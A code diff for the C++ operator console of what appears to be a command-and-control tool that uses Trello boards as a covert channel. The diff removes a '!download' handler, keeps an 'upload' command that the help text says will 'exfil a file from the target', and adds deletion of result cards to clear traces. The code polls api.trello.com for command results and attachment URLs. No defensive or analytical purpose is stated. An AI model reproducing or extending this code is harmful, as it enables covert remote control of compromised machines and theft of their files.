@@ -309,7 +309,6 @@ void RunInteractiveSession(const std::string& targetKey,
     FetchAllResultsForTarget(resListId);
 
     std::cout << "Type commands below. Use 'exit' to quit.\n";
-    std::cout << "Use '!download <path>' to fetch a file from the target (max 10 MB).\n";
     std::cout << "Use 'upload <path>' to exfil a file from the target (chunked; auto-saved under downloads\\).\n";
     while (true) {
         std::cout << targetKey << " > ";
@@ -333,68 +332,6 @@ void RunInteractiveSession(const std::string& targetKey,
             std::this_thread::sleep_for(std::chrono::seconds(pollIntervalSecs * 2));
             FetchAllResultsForTarget(resListId);
             break;
-        }
-
-        if (cmd.rfind("!download ", 0) == 0) {
-            std::string cmdCardId = PostCommandToTarget(cmdListId, cmd);
-        
-            // Wait for result card with attachment URL
-            std::string attachUrl;
-            std::string resultCardId;
-            bool downloadFailed = false;
-            auto deadline = std::chrono::steady_clock::now() + std::chrono::seconds(pollIntervalSecs * 2 + 10);
-            while (std::chrono::steady_clock::now() < deadline) {
-                std::string listPath = "/1/lists/" + resListId + "/cards?filter=open&attachments=true";
-                std::string cardsJson = HttpGet(L"api.trello.com", BuildPath(listPath).c_str());
-                auto names = JsonExtractArrayStrings(cardsJson, "name");
-                auto descs = JsonExtractArrayStrings(cardsJson, "desc");
-                auto cardIds = JsonExtractArrayStrings(cardsJson, "id");
-                for (size_t i = 0; i < names.size(); ++i) {
-                    std::string desc = UnescapeJson(descs[i]);
-                    if (desc.rfind("https://", 0) == 0) {   // see point 2 below
-                        attachUrl = desc;
-                        resultCardId = cardIds[i];
-                        break;
-                    }
-                    else if (!desc.empty()) {
-                        // error response from target (PostResults path)
-                        std::cout << "[-] Download failed: " << desc << "\n";
-                        // clean up so it doesn't break the next command/session
-                        HttpDelete(L"api.trello.com", BuildPath("/1/cards/" + cardIds[i]).c_str());
-                        downloadFailed = true;
-                        break;
-                    }
-                }
-                if (downloadFailed) break;
-
-                if (!attachUrl.empty()) break;
-                std::this_thread::sleep_for(std::chrono::seconds(1));
-            }
-            
-            if (!downloadFailed) {
-                if (attachUrl.empty()) {
-                    std::cout << "[-] Download timed out.\n";
-                    HttpDelete(L"api.trello.com", BuildPath("/1/cards/" + cmdCardId).c_str());
-                    continue;
-                }
-            
-                std::cout << "\nDownload URL:\n" << attachUrl << "\n\n";
-                std::cout << "Download the file, then type 'yes' when finished: ";
-                std::string confirm;
-                std::getline(std::cin, confirm);
-            
-                if (confirm == "yes" || confirm == "y") {
-                    UpdateCardDesc(cmdCardId, "ACK"); // cmdCardId is the id of the command card
-                    std::cout << "[+] Ack sent. Target will delete the command card.\n";
-    
-                    std::string deletePath = "/1/cards/" + resultCardId;
-                    std::wstring wDeletePath = BuildPath(deletePath);
-                    HttpDelete(L"api.trello.com", wDeletePath.c_str());
-                } else {
-                    std::cout << "[!] Not acknowledged. Command card stays until you ACK manually.\n";
-                }
-            }
-            continue;
         }
 
         if (cmd.rfind("upload ", 0) == 0) {
@@ -462,6 +399,9 @@ void RunInteractiveSession(const std::string& targetKey,
                     }
                 }
             }
+            std::string deletePath = "/1/cards/" + resultCardId;
+            std::wstring wDeletePath = BuildPath(deletePath);
+            HttpDelete(L"api.trello.com", wDeletePath.c_str());
             continue;
         }
 
